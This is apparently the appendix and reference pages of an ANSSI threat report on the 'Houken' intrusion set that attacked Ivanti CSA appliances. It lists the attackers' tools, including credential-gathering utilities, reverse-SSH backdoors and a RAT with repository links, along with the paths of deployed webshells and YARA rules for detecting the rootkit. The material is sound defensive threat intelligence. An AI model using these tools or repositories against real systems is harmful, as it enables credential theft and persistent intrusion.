+        – Suo5 - https://github.com/zema1/suo5;
+
+   • Credentials gathering:
+
+        – Searchall - https://github.com/Naturehi666/searchall;
+
+   • Backdoors and other persistence mechanisms:
+
+        – GOREVERSE (reverse_ssh) - https://github.com/NHAS/reverse_ssh/;
+        – ReverseSSH - https://github.com/Fahrj/reverse-ssh;
+        – SparkRAT - https://github.com/XZB-1248/Spark;
+
+
+
+
+                                           17/22
+                                                                            TLP:CLEAR
+                                                                            PAP:CLEAR
+                                                                          TLP:CLEAR
+                                                                          PAP:CLEAR
+
+
+
+A.4 Deployed webshell paths and filenames
+Webshells created by the attacker on compromised Ivanti CSA appliances:
+
+                                    /gsb/help.php
+                                  /gsb/uSxhmgm.php
+                                 /gsb/ZjmgmXsB.php
+                                    /rc/help.php
+                           /gsb/activate_response.php
+                                    /gsb/vxxm.php
+                                    /gsb/lock.php
+                                  /client/rcc.php
+                                  /client/rss.php
+                                      /gsb/1.php
+                                    /gsb/hsh.php
+                                /gsb/sitecheck.php
+                              /gsb/blockedcheck.php
+                            /gsb/blockedchecksss.php
+                                 /gsb/helpdesk.php
+                                    /gsb/yjci.php
+                                  /gsb/client.php
+                               /client/RCClient.php
+                              /client/LDSupport.php
+                                    /gsb/rasq.php
+                                    /gsb/view.php
+
+
+
+
+                                          18/22
+                                                                          TLP:CLEAR
+                                                                          PAP:CLEAR
+                                                                    TLP:CLEAR
+                                                                    PAP:CLEAR
+
+
+
+A.5 YARA rules for the rootkit used by the intrusion set
+    Houken
+rule Houken_Rootkit_userland_log_file {
+      meta:
+            description = "Detects log_file used in rootkit."
+            author = "ANSSI"
+            TLP = "CLEAR"
+      strings:
+            $a = "/tmp/sys.log" fullword
+      condition:
+            uint32(0) == 0x464C457F and filesize <100KB and any of them
+}
+
+rule Houken_Rootkit_kernel_strings {
+      meta:
+            description = "Detects strings in rootkit's kernel component."
+            author = "ANSSI"
+            TLP = "CLEAR"
+      strings:
+            $a = "abrtinfo:0" fullword
+            $b = "user_program_thread" fullword
+            $c = "/usr/share/empty/init" fullword
+      condition:
+            uint32(0) == 0x464C457F and filesize <100KB and any of them
+}
+
+
+
+
+                                  19/22
+                                                                    TLP:CLEAR
+                                                                    PAP:CLEAR
+                                                                                                       TLP:CLEAR
+                                                                                                       PAP:CLEAR
+
+
+
+B References
+ [1] CERT-FR. Exploitations de vulnérabilités dans Ivanti Cloud Services Appliance (CSA). Octo-
+     ber 22, 2024.
+     URL: https://www.cert.ssi.gouv.fr/alerte/CERTFR-2024-ALE-013/.
+ [2] Fortinet. Burning Zero Days: Suspected Nation- State Adversary Targets Ivanti CSA. October 14,
+     2024.
+     URL: https : / / www . fortinet . com / blog / threat - research / burning - zero - days - suspected -
+     nation-state-adversary-targets-ivanti-csa.
+ [3] CISA. Threat Actors Chained Vulnerabilities in Ivanti Cloud Service Applications. January 22,
+     2025.
+     URL: https://www.cisa.gov/news-events/cybersecurity-advisories/aa25-022a.
+ [4] HarfangLab. Further insights into Ivanti CSA 4.6 vulnerabilities exploitation. February 10, 2025.
+     URL: https://harfanglab.io/insidethelab/insights-ivanti-csa-exploitation/.
+ [5] Ivanti. Security Advisory Ivanti Cloud Service Appliance (CSA) (CVE-2024-8190). September 10,
+     2024.
+     URL: https : / / forums . ivanti . com / s / article / Security - Advisory - Ivanti - Cloud - Service -
+     Appliance-CSA-CVE-2024-8190.
+ [6] Ivanti. Security Advisory Ivanti CSA 4.6 (Cloud Services Appliance) (CVE-2024-8963). Septem-
+     ber 19, 2024.
+     URL: https : / / forums . ivanti . com / s / article / Security - Advisory - Ivanti - CSA - 4 - 6 - Cloud -
+     Services-Appliance-CVE-2024-8963.
+ [7] Ivanti. Security Advisory Ivanti CSA (Cloud Services Application) (CVE-2024-9379, CVE-2024-
+     9380, CVE-2024-9381). October 8, 2024.
+     URL: https://forums.ivanti.com/s/article/Security-Advisory-Ivanti-CSA-Cloud-Services-
+     Appliance-CVE-2024-9379-CVE-2024-9380-CVE-2024-9381.
+ [8] Mandiant. Bringing Access Back Initial Access Brokers Exploit F5 BIG-IP (CVE-2023-46747)
+     and ScreenConnect. March 21, 2024.
+     URL: https://cloud.google.com/blog/topics/threat- intelligence/initial- access- brokers-
+     exploit-f5-screenconnect.
+ [9] SentinelLABS. Follow the Smoke | China-nexus Threat Actors Hammer At the Doors of Top Tier
+     Targets. June 9, 2025.
+     URL: https://www.sentinelone.com/labs/follow- the- smoke- china- nexus- threat- actors-
+     hammer-at-the-doors-of-top-tier-targets/.
+[10]   SYNACKTIV. Open-source toolset of an Ivanti CSA attacker. May 12, 2025.
+       URL: https://www.synacktiv.com/en/publications/open-source-toolset-of-an-ivanti-csa-
+       attacker.
+[11]   Rapid7. Defending Against the Zero Day: Analyzing Attacker Behavior Post-Exploitation of Mi-
+       crosoft Exchange. March 23, 2021.
+       URL: https://www.rapid7.com/blog/post/2021/03/23/defending- against- the- zero- day-
+       analyzing-attacker-behavior-post-exploitation-of-microsoft-exchange/.
+[12]   Fortinet. Deep Dive Into a Linux Rootkit Malware | FortiGuard Labs. Fortinet Blog. January 13,
+       2025.
+       URL: https://www.fortinet.com/blog/threat- research/deep- dive- into- a- linux- rootkit-
+       malware.
+
+
+                                                    20/22
+                                                                                                       TLP:CLEAR
+                                                                                                       PAP:CLEAR
+                                                                                              TLP:CLEAR
+                                                                                              PAP:CLEAR
+
+
+
+[13]   Google Cloud Blog. Cybercrime: A Multifaceted National Security Threat. February 12, 2025.
+       URL: https://cloud.google.com/blog/topics/threat-intelligence/cybercrime-multifaceted-
+       national-security-threat.
+[14]   Github. GitHub - veo/vshell: vshell is a Remote Administration tool written in Go (RAT). Novem-
+       ber 5, 2022.
+       URL: https://web.archive.org/web/20221105062747/https://github.com/veo/vshell.
+[15]   Sysdig. UNC5174 s evolution in China s ongoing cyber warfare: From SNOWLIGHT to VShell.
+       April 15, 2025.
+       URL: https://sysdig.com/blog/unc5174-chinese-threat-actor-vshell/.
+[16]   EclecticIQ. China-Nexus Nation State Actors Exploit SAP NetWeaver (CVE-2025-31324) to Tar-
+       get Critical Infrastructures. May 13, 2025.
+       URL: https://blog.eclecticiq.com/china-nexus-nation-state-actors-exploit-sap-netweaver-
+       cve-2025-31324-to-target-critical-infrastructures.
+
+
+
+
+                                                21/22
+                                                                                              TLP:CLEAR
+                                                                                              PAP:CLEAR
+Version: 1.1 – July 1, 2025
+
+AGENCE NATIONALE DE LA SÉCURITÉ DES SYSTÈMES D’INFORMATION
+
+ANSSI – 51, boulevard de la Tour-Maubourg – 75700 PARIS 07 SP
+cyber.gouv.fr • cert.ssi.gouv.fr
+
